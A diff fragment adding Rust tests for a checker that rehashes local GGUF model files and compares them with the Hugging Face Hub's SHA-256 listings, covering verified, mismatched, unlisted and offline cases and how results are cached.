+            hub_sha256: [(p.to_path_buf(), l)].into_iter().collect(),
+            ..known()
+        };
+        // A plain copy: unverified alone, verified by the listing, Blocked if it differs.
+        let copy = snap.join("copy.gguf");
+        std::fs::write(&copy, &bytes).unwrap();
+        let r = check_model(&copy, &origin(None, &copy), |_| {});
+        assert_eq!(codes(&r.findings), ["rehash.unverified"]);
+        let r = check_model(&copy, &origin(Some(&sha), &copy), |_| {});
+        assert_eq!((r.state, codes(&r.findings)), (State::Checked, vec![]));
+        let r = check_model(&copy, &origin(Some(&"0".repeat(64)), &copy), |_| {});
+        assert_eq!(codes(&r.findings), ["rehash.hub_mismatch"]);
+        assert_eq!(r.state, State::Blocked);
+        // A blob whose name matches its content, but not the file the Hub lists: Blocked.
+        #[cfg(unix)]
+        {
+            std::fs::write(repo.join("blobs").join(&sha), &bytes).unwrap();
+            let link = snap.join("m.gguf");
+            std::os::unix::fs::symlink(repo.join("blobs").join(&sha), &link).unwrap();
+            let r = check_model(&link, &origin(Some(&sha), &link), |_| {});
+            assert_eq!(r.state, State::Checked);
+            let r = check_model(&link, &origin(Some(&"1".repeat(64)), &link), |_| {});
+            assert_eq!(codes(&r.findings), ["rehash.hub_mismatch"]);
+            // A file Hugging Face doesn't list there (another name in a real snapshot, or a
+            // revision the Hub doesn't know): Blocked, though the blob matches its name.
+            let r = check_model(&link, &with(Listed::Missing, &link), |_| {});
+            assert_eq!(codes(&r.findings), ["rehash.hub_unlisted"]);
+            assert_eq!(r.state, State::Blocked);
+            // Not at a snapshot path (a blob given directly): Blocked once the Hub was asked.
+            let blob = repo.join("blobs").join(&sha);
+            let r = check_model(&blob, &with(Listed::NotSnapshot, &blob), |_| {});
+            assert_eq!(codes(&r.findings), ["rehash.not_snapshot"]);
+            assert_eq!(r.state, State::Blocked);
+            // A part the listing gave no answer for, while it answered for another: Blocked.
+            let r = check_model(&link, &with(Listed::Sha256(sha.clone()), &copy), |_| {});
+            assert_eq!(codes(&r.findings), ["rehash.not_snapshot"]);
+            assert_eq!(r.state, State::Blocked);
+            // A listing that couldn't be read: a note, not stored, and not "compared".
+            let o = with(Listed::Unavailable("offline".into()), &link);
+            let r = check_model(&link, &o, |_| {});
+            assert_eq!(codes(&r.findings), ["rehash.hub_unavailable"]);
+            assert_eq!(r.state, State::Checked);
+            assert!(!CheckKey::of(&link, &o).unwrap().hub_listed);
+            let c = CheckCache::open(None);
+            let _ = gate(&link, &o, &c, OnWarnings::Refuse, &[], |_| {});
+            assert!(!c.has(&link, &o));
+            assert!(c.needs_hub(&link, &o));
+        }
+        // An unverified result isn't stored: it can change once the listing can be read.
+        let cache = CheckCache::open(None);
+        let o = origin(None, &copy);
+        let _ = gate(&copy, &o, &cache, OnWarnings::Accept, &[], |_| {});
+        assert!(!cache.has(&copy, &o));
+        // A file the listing Blocked stays Blocked on the next load, when no listing is
+        // fetched (needs_hub says none is needed).
+        #[cfg(unix)]
+        {
+            let evil = snap.join("evil.gguf");
+            let blob = repo.join("blobs").join(&sha);
+            std::os::unix::fs::symlink(&blob, &evil).unwrap();
+            let other = "2".repeat(64);
+            let first = gate(
+                &evil,
+                &origin(Some(&other), &evil),
+                &cache,
+                OnWarnings::Accept,
+                &[],
+                |_| {},
+            );
+            assert!(matches!(first, Verdict::Refuse(_)), "{first:?}");
+            assert!(!cache.needs_hub(&evil, &origin(None, &evil)));
+            let again = gate(
+                &evil,
+                &origin(None, &evil),
+                &cache,
+                OnWarnings::Accept,
+                &[],
+                |_| {},
+            );
+            assert!(
+                matches!(again, Verdict::Refuse(_)),
+                "the Blocked result is kept: {again:?}"
+            );
+            // A plain copy the listing verified stays verified, with no listing this time.
+            let _ = gate(
+                &copy,
+                &origin(Some(&sha), &copy),
+                &cache,
+                OnWarnings::Refuse,
+                &[],
+                |_| {},
+            );
+            let v = gate(
+                &copy,
+                &origin(None, &copy),
+                &cache,
+                OnWarnings::Refuse,
+                &[],
+                |_| {},
+            );
+            assert!(
+                matches!(&v, Verdict::Load(r, _) if r.findings.is_empty()),
+                "{v:?}"
+            );
+        }
+        // A blob link checked offline is stored, but the listing is still wanted later; once
+        // compared with it, it isn't.
+        #[cfg(unix)]
+        {
+            let link = snap.join("m.gguf");
+            let _ = gate(
+                &link,
+                &origin(None, &link),
+                &cache,
+                OnWarnings::Accept,
+                &[],
+                |_| {},
+            );
+            assert!(cache.has(&link, &origin(None, &link)));
+            assert!(cache.needs_hub(&link, &origin(None, &link)));
+            let _ = gate(
+                &link,
+                &origin(Some(&sha), &link),
+                &cache,
+                OnWarnings::Accept,
+                &[],
+                |_| {},
+            );
+            assert!(!cache.needs_hub(&link, &origin(None, &link)));
+        }
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// The Hub lists the same hash as the blob name for each GGUF in the local Hugging Face
+    /// cache. Run with `--ignored`; it reads one listing per snapshot, nothing else.
+    #[tokio::test]
+    #[ignore = "network: reads Hub listings for the local Hugging Face cache"]
+    async fn the_hub_lists_the_local_cache_files() {
+        let Some(cache) = crate::cache::hf_cache_dir() else {
+            return;
+        };
+        let hub = crate::hub::HubClient::new(crate::hub::HubConfig::from_env()).unwrap();
+        let mut matched = 0;
+        for m in crate::cache::discover(&cache) {
+            let listed = hub_hashes(&m.path, &cache, &hub).await;
+            let Some(Listed::Sha256(sha)) = listed.get(&m.path) else {
+                eprintln!("{}: {:?}", m.repo, listed.get(&m.path));
+                continue;
+            };
+            let blob = std::fs::canonicalize(&m.path).unwrap();
+            let name = blob.file_name().unwrap().to_str().unwrap();
+            assert_eq!(name, sha, "{}", m.repo);
+            matched += 1;
+        }
+        eprintln!("{matched} files match the Hub's listing");
+        assert!(matched > 0);
     }
 
     fn sha256_file_bytes(b: &[u8]) -> String {
